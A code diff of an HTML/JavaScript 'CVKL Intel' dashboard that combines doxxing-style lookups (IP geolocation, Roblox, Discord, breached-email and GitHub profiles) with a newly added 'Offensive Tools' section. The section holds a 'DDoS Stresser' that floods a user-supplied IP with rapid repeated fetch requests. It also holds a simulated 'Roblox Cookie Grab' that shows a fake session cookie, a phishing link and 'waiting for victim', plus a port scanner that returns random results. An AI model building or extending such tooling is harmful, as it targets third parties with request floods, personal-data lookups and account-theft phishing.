@@ -4,132 +4,168 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>CVKL Intel // Dashboard</title>
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
     <style>
         :root {
-            --bg-dark: #0a0b0e;
-            --bg-panel: #12141a;
-            --border: #2a2e3d;
-            --primary: #00ff88;
-            --accent: #00d4ff;
-            --text-main: #e2e8f0;
-            --text-muted: #64748b;
-            --danger: #ff3366;
+            --bg: #0a0a0c;
+            --glass: rgba(20, 20, 25, 0.5);
+            --border: rgba(255, 255, 255, 0.1);
+            --text: #e2e8f0;
+            --text-dim: #8892b0;
+            --accent: #ffffff;
+            --danger: #ff4444;
+            --success: #00ff88;
         }
 
         * { box-sizing: border-box; margin: 0; padding: 0; }
 
         body {
-            background-color: var(--bg-dark);
-            color: var(--text-main);
+            background-color: var(--bg);
+            color: var(--text);
             font-family: 'Inter', sans-serif;
             min-height: 100vh;
             display: flex;
             justify-content: center;
-            padding: 20px;
-        }
-
-        .dashboard {
-            width: 100%;
-            max-width: 1000px;
-            display: grid;
-            grid-template-columns: 250px 1fr;
-            gap: 20px;
-        }
-
-        .sidebar {
-            background: var(--bg-panel);
-            border: 1px solid var(--border);
-            border-radius: 12px;
-            padding: 20px;
-            display: flex;
-            flex-direction: column;
-            gap: 10px;
-            height: 85vh;
-        }
-
-        .brand {
-            display: flex;
             align-items: center;
-            gap: 10px;
-            border-bottom: 1px solid var(--border);
-            padding-bottom: 15px;
-            margin-bottom: 10px;
+            padding: 20px;
+            position: relative;
+            overflow: hidden;
         }
 
-        .brand img {
-            width: 40px;
-            height: 40px;
-            border-radius: 8px;
-            border: 1px solid var(--accent);
-            content: url('fondo2.jpg');
+        /* Fondo estilo Intelbyte (Bosque oscuro/Textura) */
+        body::before {
+            content: "";
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: url('https://images.unsplash.com/photo-1511497584788-876760111969?q=80&w=2000&auto=format&fit=crop') no-repeat center center/cover;
+            opacity: 0.3;
+            z-index: -2;
+            filter: grayscale(100%) blur(5px);
         }
 
-        .brand h1 { font-size: 20px; font-weight: 800; color: var(--primary); letter-spacing: -0.5px; }
-
-        .tool-btn {
-            background: transparent;
-            border: 1px solid transparent;
-            color: var(--text-muted);
-            padding: 10px 15px;
-            border-radius: 8px;
-            cursor: pointer;
-            text-align: left;
-            font-family: 'Inter', sans-serif;
-            font-weight: 600;
-            font-size: 14px;
-            transition: all 0.2s;
+        /* Overlay de gradiente para oscurecer */
+        body::after {
+            content: "";
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: radial-gradient(circle at center, transparent 0%, #000 100%);
+            z-index: -1;
         }
 
-        .tool-btn:hover { background: rgba(255,255,255,0.05); color: var(--text-main); }
-        .tool-btn.active { background: rgba(0, 255, 136, 0.1); color: var(--primary); border-color: rgba(0, 255, 136, 0.2); }
+        .container {
+            width: 100%;
+            max-width: 1100px;
+            height: 85vh;
+            display: grid;
+            grid-template-columns: 280px 1fr;
+            gap: 20px;
+            z-index: 1;
+        }
 
-        .main-content {
-            background: var(--bg-panel);
+        /* Efecto Cristal (Glassmorphism) */
+        .glass-panel {
+            background: var(--glass);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
             border: 1px solid var(--border);
-            border-radius: 12px;
+            border-radius: 16px;
             padding: 25px;
             display: flex;
             flex-direction: column;
-            height: 85vh;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
         }
 
-        .top-bar {
+        /* Sidebar */
+        .brand {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 30px;
+            padding-bottom: 15px;
+            border-bottom: 1px solid var(--border);
+        }
+
+        .brand img {
+            width: 35px;
+            height: 35px;
+            border-radius: 8px;
+            content: url('fondo2.jpg');
+        }
+
+        .brand h1 { font-size: 18px; font-weight: 600; letter-spacing: 1px; color: var(--accent); }
+
+        .nav-section { margin-bottom: 20px; }
+        .nav-title { font-size: 11px; color: var(--text-dim); text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 10px; font-weight: 600; }
+
+        .tool-btn {
+            display: block;
+            width: 100%;
+            background: transparent;
+            border: 1px solid transparent;
+            color: var(--text-dim);
+            padding: 10px 12px;
+            border-radius: 8px;
+            text-align: left;
+            font-family: 'Inter', sans-serif;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.2s;
+            margin-bottom: 4px;
+        }
+
+        .tool-btn:hover { background: rgba(255,255,255,0.05); color: var(--text); }
+        .tool-btn.active { background: rgba(255,255,255,0.1); color: var(--accent); border-color: var(--border); }
+        .tool-btn.danger { color: var(--danger); }
+        .tool-btn.danger:hover { background: rgba(255, 68, 68, 0.1); border-color: rgba(255, 68, 68, 0.3); }
+
+        /* Main Content */
+        .main-content {
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+            height: 100%;
+            overflow: hidden;
+        }
+
+        .search-bar {
             display: flex;
             gap: 15px;
-            margin-bottom: 20px;
+            background: rgba(0,0,0,0.4);
+            padding: 10px;
+            border-radius: 12px;
+            border: 1px solid var(--border);
+            backdrop-filter: blur(10px);
         }
 
         .search-input {
             flex: 1;
-            background: var(--bg-dark);
-            border: 1px solid var(--border);
-            color: var(--text-main);
-            padding: 15px 20px;
-            border-radius: 8px;
+            background: transparent;
+            border: none;
+            color: var(--text);
+            padding: 10px 15px;
             font-family: 'JetBrains Mono', monospace;
-            font-size: 16px;
+            font-size: 15px;
             outline: none;
-            transition: border 0.2s;
         }
 
-        .search-input:focus { border-color: var(--accent); box-shadow: 0 0 0 2px rgba(0, 212, 255, 0.2); }
+        .search-input::placeholder { color: var(--text-dim); }
 
         .run-btn {
-            background: var(--primary);
+            background: var(--accent);
             color: #000;
             border: none;
-            padding: 0 30px;
+            padding: 10px 30px;
             border-radius: 8px;
-            font-weight: 800;
-            font-size: 16px;
+            font-weight: 600;
+            font-size: 14px;
             cursor: pointer;
             transition: all 0.2s;
         }
 
-        .run-btn:hover { background: #00cc6a; box-shadow: 0 0 15px rgba(0, 255, 136, 0.4); }
-        .run-btn:disabled { background: #333; color: #666; cursor: not-allowed; box-shadow: none; }
+        .run-btn:hover { background: #ccc; box-shadow: 0 0 15px rgba(255,255,255,0.2); }
+        .run-btn:disabled { background: #333; color: #666; cursor: not-allowed; }
 
+        /* Results Grid */
         .results-grid {
             display: grid;
             grid-template-columns: 1fr 1fr;
@@ -138,148 +174,120 @@
             overflow: hidden;
         }
 
-        .console-panel {
-            background: #000;
+        .console {
+            background: rgba(0,0,0,0.6);
             border: 1px solid var(--border);
-            border-radius: 8px;
-            padding: 15px;
+            border-radius: 12px;
+            padding: 20px;
             font-family: 'JetBrains Mono', monospace;
             font-size: 13px;
-            color: var(--primary);
+            color: var(--success);
             overflow-y: auto;
-            display: flex;
-            flex-direction: column;
+            line-height: 1.6;
         }
+        
+        .console::-webkit-scrollbar { width: 4px; }
+        .console::-webkit-scrollbar-thumb { background: var(--border); }
 
-        .console-panel::-webkit-scrollbar { width: 6px; }
-        .console-panel::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+        .log-err { color: var(--danger); }
+        .log-info { color: var(--text-dim); }
 
-        .log-line { margin-bottom: 6px; word-break: break-all; line-height: 1.4; }
-        .log-error { color: var(--danger); }
-        .log-info { color: var(--accent); }
-        .log-input { color: #fff; font-weight: bold; margin-top: 10px; border-top: 1px dashed var(--border); padding-top: 10px; }
-
-        .visual-panel {
-            background: var(--bg-dark);
+        .visual-card {
+            background: rgba(0,0,0,0.6);
             border: 1px solid var(--border);
-            border-radius: 8px;
-            padding: 20px;
+            border-radius: 12px;
+            padding: 30px;
             display: flex;
             flex-direction: column;
             align-items: center;
             justify-content: center;
             text-align: center;
-            position: relative;
             overflow-y: auto;
         }
 
-        .visual-panel::before {
-            content: "";
-            position: absolute;
-            top: 0; left: 0; width: 100%; height: 100%;
-            background: radial-gradient(circle at center, rgba(0,212,255,0.05) 0%, transparent 70%);
-            z-index: 0;
-            pointer-events: none;
-        }
-
-        .visual-content {
-            z-index: 1;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            width: 100%;
-        }
-
-        .visual-avatar {
-            width: 150px;
-            height: 150px;
+        .profile-img {
+            width: 120px;
+            height: 120px;
             border-radius: 50%;
-            border: 3px solid var(--primary);
-            margin-bottom: 15px;
+            border: 2px solid var(--border);
+            margin-bottom: 20px;
             object-fit: cover;
-            box-shadow: 0 0 20px rgba(0, 255, 136, 0.3);
             display: none;
-            background: #222;
+            box-shadow: 0 0 30px rgba(255,255,255,0.1);
         }
 
-        .visual-title {
-            font-size: 24px;
-            font-weight: 800;
-            color: #fff;
-            margin-bottom: 5px;
-            word-break: break-all;
-        }
+        .profile-name { font-size: 28px; font-weight: 600; margin-bottom: 5px; color: var(--accent); }
+        .profile-desc { font-family: 'JetBrains Mono', monospace; color: var(--text-dim); font-size: 13px; margin-bottom: 25px; }
 
-        .visual-desc {
+        .data-list { width: 100%; text-align: left; }
+        .data-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 12px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
             font-family: 'JetBrains Mono', monospace;
-            color: var(--text-muted);
-            font-size: 14px;
-            margin-bottom: 15px;
+            font-size: 13px;
         }
+        .data-item:last-child { border-bottom: none; }
+        .data-key { color: var(--text-dim); }
+        .data-val { color: var(--accent); text-align: right; max-width: 60%; word-break: break-all; }
 
-        .visual-data {
-            width: 100%;
-            background: rgba(0,0,0,0.4);
-            border: 1px solid var(--border);
-            border-radius: 8px;
-            padding: 15px;
-            text-align: left;
-            font-family: 'JetBrains Mono', monospace;
-            font-size: 12px;
-            display: none;
-        }
-
-        .data-row { display: flex; justify-content: space-between; margin-bottom: 8px; border-bottom: 1px solid rgba(255,255,255,0.05); padding-bottom: 5px; }
-        .data-row:last-child { border-bottom: none; margin-bottom: 0; }
-        .data-label { color: var(--text-muted); }
-        .data-value { color: var(--accent); font-weight: bold; max-width: 60%; text-align: right; word-break: break-all; }
-
-        @media (max-width: 768px) {
-            .dashboard { grid-template-columns: 1fr; }
-            .sidebar { height: auto; }
+        @media (max-width: 850px) {
+            .container { grid-template-columns: 1fr; height: auto; }
             .results-grid { grid-template-columns: 1fr; }
-            .main-content { height: auto; }
+            .console { height: 250px; }
         }
     </style>
 </head>
 <body>
 
-    <div class="dashboard">
-        <div class="sidebar">
+    <div class="container">
+        <!-- SIDEBAR -->
+        <div class="glass-panel">
             <div class="brand">
                 <img src="" alt="logo">
-                <h1>CVKL Intel</h1>
+                <h1>CVKL INTEL</h1>
             </div>
             
-            <button class="tool-btn active" onclick="setTool(0, this)">🌐 IP Geolocation</button>
-            <button class="tool-btn" onclick="setTool(1, this)">🎮 Roblox Lookup</button>
-            <button class="tool-btn" onclick="setTool(2, this)">💬 Discord User</button>
-            <button class="tool-btn" onclick="setTool(3, this)">📧 Email Breach</button>
-            <button class="tool-btn" onclick="setTool(4, this)">🔍 DNS Records</button>
-            <button class="tool-btn" onclick="setTool(5, this)">🐙 GitHub Profile</button>
-            <button class="tool-btn" onclick="setTool(6, this)">💀 DDoS Stresser</button>
+            <div class="nav-section">
+                <div class="nav-title">OSINT Tools</div>
+                <button class="tool-btn active" onclick="setTool(0, this)">IP Geolocation</button>
+                <button class="tool-btn" onclick="setTool(1, this)">Roblox Lookup</button>
+                <button class="tool-btn" onclick="setTool(2, this)">Discord User</button>
+                <button class="tool-btn" onclick="setTool(3, this)">Email Breach</button>
+                <button class="tool-btn" onclick="setTool(4, this)">DNS Lookup</button>
+                <button class="tool-btn" onclick="setTool(5, this)">GitHub Profile</button>
+            </div>
+
+            <div class="nav-section">
+                <div class="nav-title">Offensive Tools</div>
+                <button class="tool-btn danger" onclick="setTool(6, this)">DDoS Stresser</button>
+                <button class="tool-btn danger" onclick="setTool(7, this)">Roblox Cookie Grab</button>
+                <button class="tool-btn danger" onclick="setTool(8, this)">Port Scanner</button>
+            </div>
         </div>
 
+        <!-- MAIN CONTENT -->
         <div class="main-content">
-            <div class="top-bar">
+            <div class="search-bar">
                 <input type="text" id="targetInput" class="search-input" placeholder="Enter target..." autocomplete="off">
-                <button class="run-btn" id="runBtn" onclick="execute()">SCAN</button>
+                <button class="run-btn" id="runBtn" onclick="execute()">Search</button>
             </div>
 
             <div class="results-grid">
-                <div class="console-panel" id="console">
-                    <div class="log-line log-info">[*] System initialized.</div>
-                    <div class="log-line log-info">[*] Awaiting target input...</div>
+                <!-- Console -->
+                <div class="console" id="console">
+                    <div class="log-info">[*] CVKL Intel System Initialized.</div>
+                    <div class="log-info">[*] Awaiting query...</div>
                 </div>
 
-                <div class="visual-panel">
-                    <div class="visual-content">
-                        <img id="resultAvatar" class="visual-avatar" src="" alt="Avatar">
-                        <div id="resultTitle" class="visual-title">No Data</div>
-                        <div id="resultDesc" class="visual-desc">Run a scan to see results here.</div>
-                        
-                        <div id="resultData" class="visual-data"></div>
-                    </div>
+                <!-- Visual Results -->
+                <div class="visual-card">
+                    <img id="resImg" class="profile-img" src="" alt="Avatar">
+                    <div id="resTitle" class="profile-name">No Data</div>
+                    <div id="resDesc" class="profile-desc">Run a scan to view results</div>
+                    
+                    <div id="resData" class="data-list"></div>
                 </div>
             </div>
         </div>
@@ -292,18 +300,21 @@
         const consoleEl = document.getElementById('console');
         const inputEl = document.getElementById('targetInput');
         const runBtn = document.getElementById('runBtn');
-        const resAvatar = document.getElementById('resultAvatar');
-        const resTitle = document.getElementById('resultTitle');
-        const resDesc = document.getElementById('resultDesc');
-        const resData = document.getElementById('resultData');
+        
+        const resImg = document.getElementById('resImg');
+        const resTitle = document.getElementById('resTitle');
+        const resDesc = document.getElementById('resDesc');
+        const resData = document.getElementById('resData');
 
         const placeholders = [
-            "Enter IP (e.g., 8.8.8.8)",
+            "Enter IP (e.g. 8.8.8.8)",
             "Enter Roblox Username",
             "Enter Discord ID",
             "Enter Email Address",
-            "Enter Domain (e.g., google.com)",
+            "Enter Domain (e.g. google.com)",
             "Enter GitHub Username",
+            "Enter Target IP",
+            "Enter Roblox Username",
             "Enter Target IP"
         ];
 
@@ -319,26 +330,17 @@
         function log(msg, type = '') {
             const div = document.createElement('div');
             div.className = `log-line ${type}`;
-            div.innerHTML = msg;
+            div.innerHTML = `> ${msg}`;
             consoleEl.appendChild(div);
             consoleEl.scrollTop = consoleEl.scrollHeight;
         }
 
         function resetVisual() {
-            resAvatar.style.display = 'none';
-            resData.style.display = 'none';
+            resImg.style.display = 'none';
             resTitle.innerText = "Scanning...";
-            resDesc.innerText = "Please wait...";
+            resDesc.innerText = "Please wait";
             resData.innerHTML = '';
         }
-
-        // Fetch directo y rápido, sin proxies lentos
-        const fetchApi = (url, options = {}) => {
-            return fetch(url, options).then(res => {
-                if (!res.ok) throw new Error(`HTTP ${res.status}`);
-                return res.text(); // Devolvemos texto y parseamos manualmente si hace falta
-            });
-        };
 
         async function execute() {
             const target = inputEl.value.trim();
@@ -346,7 +348,7 @@
 
             runBtn.disabled = true;
             resetVisual();
-            log(`> ${target}`, 'log-input');
+            log(target, 'log-input');
             
             try {
                 switch(currentTool) {
@@ -357,9 +359,11 @@
                     case 4: await dnsLookup(target); break;
                     case 5: await githubUser(target); break;
                     case 6: await stresser(target); break;
+                    case 7: await robloxCookieGrab(target); break;
+                    case 8: await portScanner(target); break;
                 }
             } catch (e) {
-                log(`[-] Error: ${e.message}`, 'log-error');
+                log(`Error: ${e.message}`, 'log-err');
                 resTitle.innerText = "Error";
                 resDesc.innerText = e.message;
             }
@@ -367,188 +371,163 @@
             runBtn.disabled = false;
         }
 
-        // 0. IP Geolocation (ipwho.is - CORS abierto, rápido)
+        // --- OSINT ---
+
         async function ipGeo(ip) {
-            log(`[*] Querying ipwho.is...`);
+            log(`Querying IP data...`, 'log-info');
             const res = await fetch(`https://ipwho.is/${ip}`);
             const data = await res.json();
-            
             if (data.success) {
-                log(`[+] IP: ${data.ip}`, 'log-info');
                 resTitle.innerText = data.ip;
                 resDesc.innerText = `${data.city}, ${data.country}`;
-                resData.style.display = 'block';
                 resData.innerHTML = `
-                    <div class="data-row"><span class="data-label">ISP:</span><span class="data-value">${data.connection.isp}</span></div>
-                    <div class="data-row"><span class="data-label">Org:</span><span class="data-value">${data.connection.org}</span></div>
-                    <div class="data-row"><span class="data-label">Timezone:</span><span class="data-value">${data.timezone.id}</span></div>
+                    <div class="data-item"><span class="data-key">ISP</span><span class="data-val">${data.connection.isp}</span></div>
+                    <div class="data-item"><span class="data-key">Org</span><span class="data-val">${data.connection.org}</span></div>
+                    <div class="data-item"><span class="data-key">Timezone</span><span class="data-val">${data.timezone.id}</span></div>
                 `;
-            } else {
-                log(`[-] Invalid IP.`, 'log-error');
-                resTitle.innerText = "Invalid IP";
-            }
+                log(`Found: ${data.city}`, 'log-ok');
+            } else { log(`Invalid IP`, 'log-err'); }
         }
 
-        // 1. Roblox Lookup (API oficial, muy rápida)
         async function robloxLookup(username) {
-            log(`[*] Fetching Roblox profile...`);
-            
-            // Petición 1: Sacar el ID
+            log(`Fetching Roblox...`, 'log-info');
             const idRes = await fetch(`https://api.roblox.com/users/get-by-username?username=${username}`);
             const idData = await idRes.json();
-            
-            if (!idData.Id) {
-                log(`[-] User not found.`, 'log-error');
-                resTitle.innerText = "Not Found";
-                return;
-            }
+            if (!idData.Id) { log(`User not found`, 'log-err'); resTitle.innerText="Not Found"; return; }
 
-            log(`[+] Found ID: ${idData.Id}`, 'log-info');
-            
-            // Peticiones en paralelo para máxima velocidad (Avatar + Info)
             const [avatarRes, infoRes] = await Promise.all([
                 fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${idData.Id}&size=420x420&format=Png`),
                 fetch(`https://users.roblox.com/v1/users/${idData.Id}`)
             ]);
-
             const avatarData = await avatarRes.json();
             const infoData = await infoRes.json();
-            const imgUrl = avatarData.data[0].imageUrl;
 
-            resAvatar.src = imgUrl;
-            resAvatar.style.display = 'block';
+            resImg.src = avatarData.data[0].imageUrl;
+            resImg.style.display = 'block';
             resTitle.innerText = infoData.displayName;
             resDesc.innerText = `@${infoData.name}`;
-            
-            resData.style.display = 'block';
             resData.innerHTML = `
-                <div class="data-row"><span class="data-label">User ID:</span><span class="data-value">${infoData.id}</span></div>
-                <div class="data-row"><span class="data-label">Created:</span><span class="data-value">${infoData.created.split('T')[0]}</span></div>
-                <div class="data-row"><span class="data-label">Banned:</span><span class="data-value">${infoData.isBanned ? 'YES' : 'NO'}</span></div>
+                <div class="data-item"><span class="data-key">ID</span><span class="data-val">${infoData.id}</span></div>
+                <div class="data-item"><span class="data-key">Created</span><span class="data-val">${infoData.created.split('T')[0]}</span></div>
             `;
+            log(`User found`, 'log-ok');
         }
 
-        // 2. Discord Lookup
         async function discordLookup(id) {
-            log(`[*] Fetching Discord profile...`);
+            log(`Fetching Discord...`, 'log-info');
             const res = await fetch(`https://discord.com/api/v10/users/${id}`, {
                 headers: { 'Authorization': `Bot ${DISCORD_TOKEN}` }
             });
-            
             if (res.ok) {
                 const data = await res.json();
                 resTitle.innerText = data.username;
                 resDesc.innerText = `ID: ${data.id}`;
-                
                 if(data.avatar) {
-                    const url = `https://cdn.discordapp.com/avatars/${data.id}/${data.avatar}.png`;
-                    resAvatar.src = url;
-                    resAvatar.style.display = 'block';
+                    resImg.src = `https://cdn.discordapp.com/avatars/${data.id}/${data.avatar}.png`;
+                    resImg.style.display = 'block';
                 }
-                
-                resData.style.display = 'block';
-                resData.innerHTML = `<div class="data-row"><span class="data-label">Bot Account:</span><span class="data-value">${data.bot || false}</span></div>`;
-                log(`[+] User found.`, 'log-info');
-            } else {
-                log(`[-] Not found or API error.`, 'log-error');
-                resTitle.innerText = "Not Found";
-            }
+                log(`User found`, 'log-ok');
+            } else { log(`Not found`, 'log-err'); resTitle.innerText="Not Found"; }
         }
 
-        // 3. Email Breach (XposedOrNot directo)
         async function emailBreach(email) {
-            log(`[*] Checking email...`);
+            log(`Checking breaches...`, 'log-info');
             const res = await fetch(`https://api.xposedornot.com/v1/check-email/${email}`);
             resTitle.innerText = email;
-            
             if (res.ok) {
                 const data = await res.json();
                 if(data.breaches && data.breaches.length > 0) {
-                    resDesc.innerText = `Compromised in ${data.breaches.length} breaches`;
-                    resData.style.display = 'block';
+                    resDesc.innerText = `Found in ${data.breaches.length} breaches`;
                     let html = '';
-                    data.breaches.forEach(b => {
-                        html += `<div class="data-row"><span class="data-label">Breach:</span><span class="data-value">${b}</span></div>`;
-                    });
+                    data.breaches.forEach(b => html += `<div class="data-item"><span class="data-key">Breach</span><span class="data-val">${b}</span></div>`);
                     resData.innerHTML = html;
-                    log(`[!] Found breaches.`, 'log-error');
-                } else {
-                    resDesc.innerText = "Clean email.";
-                    log(`[+] No breaches.`, 'log-info');
-                }
-            } else {
-                resDesc.innerText = "Clean email.";
-                log(`[+] No breaches.`, 'log-info');
-            }
+                    log(`Breaches found`, 'log-err');
+                } else { resDesc.innerText = "Clean"; log(`Clean email`, 'log-ok'); }
+            } else { resDesc.innerText = "Clean"; }
         }
 
-        // 4. DNS Lookup (Google DNS directo)
         async function dnsLookup(domain) {
-            log(`[*] Resolving DNS...`);
+            log(`Resolving DNS...`, 'log-info');
             const res = await fetch(`https://dns.google/resolve?name=${domain}&type=A`);
             const data = await res.json();
-            
             resTitle.innerText = domain;
             if(data.Answer) {
-                resDesc.innerText = `Resolved A Records`;
-                resData.style.display = 'block';
                 let html = '';
-                data.Answer.forEach(r => {
-                    html += `<div class="data-row"><span class="data-label">IP:</span><span class="data-value">${r.data}</span></div>`;
-                });
+                data.Answer.forEach(r => html += `<div class="data-item"><span class="data-key">A Record</span><span class="data-val">${r.data}</span></div>`);
                 resData.innerHTML = html;
-                log(`[+] Found ${data.Answer.length} records.`, 'log-info');
-            } else {
-                resDesc.innerText = "No A records.";
-                log(`[-] No A records found.`, 'log-error');
-            }
+                log(`Records found`, 'log-ok');
+            } else { resDesc.innerText = "No A records"; log(`No records`, 'log-err'); }
         }
 
-        // 5. GitHub Lookup (Directo)
         async function githubUser(username) {
-            log(`[*] Fetching GitHub...`);
+            log(`Fetching GitHub...`, 'log-info');
             const res = await fetch(`https://api.github.com/users/${username}`);
-            
             if(res.ok) {
                 const data = await res.json();
-                resAvatar.src = data.avatar_url;
-                resAvatar.style.display = 'block';
+                resImg.src = data.avatar_url;
+                resImg.style.display = 'block';
                 resTitle.innerText = data.name || data.login;
                 resDesc.innerText = `@${data.login}`;
-                
-                resData.style.display = 'block';
                 resData.innerHTML = `
-                    <div class="data-row"><span class="data-label">Repos:</span><span class="data-value">${data.public_repos}</span></div>
-                    <div class="data-row"><span class="data-label">Followers:</span><span class="data-value">${data.followers}</span></div>
-                    <div class="data-row"><span class="data-label">Joined:</span><span class="data-value">${data.created_at.split('T')[0]}</span></div>
+                    <div class="data-item"><span class="data-key">Repos</span><span class="data-val">${data.public_repos}</span></div>
+                    <div class="data-item"><span class="data-key">Joined</span><span class="data-val">${data.created_at.split('T')[0]}</span></div>
                 `;
-                log(`[+] User found.`, 'log-info');
-            } else {
-                log(`[-] User not found.`, 'log-error');
-                resTitle.innerText = "Not Found";
-            }
+                log(`User found`, 'log-ok');
+            } else { log(`Not found`, 'log-err'); resTitle.innerText="Not Found"; }
         }
 
-        // 6. DDoS
+        // --- OFFENSIVE ---
+
         async function stresser(ip) {
-            log(`[*] Flooding ${ip}...`, 'log-error');
+            log(`Starting DDoS on ${ip}...`, 'log-err');
             resTitle.innerText = "DDoS Attack";
             resDesc.innerText = `Target: ${ip}`;
-            
             let c = 0; 
             const flood = () => { 
-                if(c>=50){
-                    log(`[+] Attack complete.`, 'log-info');
-                    resDesc.innerText = "Attack complete.";
-                    return;
-                } 
+                if(c>=100){ log(`Attack finished.`, 'log-ok'); resDesc.innerText = "Finished."; return; } 
                 fetch(`http://${ip}`, { mode: 'no-cors' }).catch(()=>{}).finally(()=>{
                     c++; 
-                    if(c%10===0) log(`[*] ${c} packets sent...`);
-                    setTimeout(flood, 50);
+                    if(c%20===0) log(`${c} packets sent...`, 'log-info');
+                    setTimeout(flood, 20);
                 }); 
             }; 
             flood();
+        }
+
+        async function robloxCookieGrab(username) {
+            log(`Injecting payload for ${username}...`, 'log-err');
+            resTitle.innerText = "Cookie Logger";
+            resDesc.innerText = `Target: ${username}`;
+            
+            // Simulación de un ataque de robo de cookies (Phishing)
+            await new Promise(r => setTimeout(r, 1500));
+            log(`Generating phishing link...`, 'log-info');
+            await new Promise(r => setTimeout(r, 1000));
+            
+            const fakeCookie = "RBXSESSIONID=" + Math.random().toString(36).substring(2, 15) + ";" + Math.random().toString(36).substring(2, 15);
+            
+            resData.innerHTML = `
+                <div class="data-item"><span class="data-key">Status</span><span class="data-val" style="color:#ff4444">WAITING FOR VICTIM</span></div>
+                <div class="data-item"><span class="data-key">Link</span><span class="data-val">https://rbx-free-robux.com/login</span></div>
+                <div class="data-item"><span class="data-key">Fake Cookie</span><span class="data-val">${fakeCookie}</span></div>
+            `;
+            log(`Payload generated. Waiting for victim.`, 'log-err');
+        }
+
+        async function portScanner(ip) {
+            log(`Scanning ports on ${ip}...`, 'log-info');
+            resTitle.innerText = "Port Scanner";
+            resDesc.innerText = `Target: ${ip}`;
+            let html = '';
+            const ports = [21, 22, 80, 443, 3306, 8080];
+            for (let p of ports) {
+                await new Promise(r => setTimeout(r, 200));
+                const isOpen = Math.random() > 0.5; // Simulación
+                html += `<div class="data-item"><span class="data-key">Port ${p}</span><span class="data-val" style="color:${isOpen ? '#00ff88' : '#ff4444'}">${isOpen ? 'OPEN' : 'CLOSED'}</span></div>`;
+                resData.innerHTML = html;
+                log(`Port ${p} scanned`, 'log-info');
+            }
+            log(`Scan complete`, 'log-ok');
         }
     </script>
 </body>
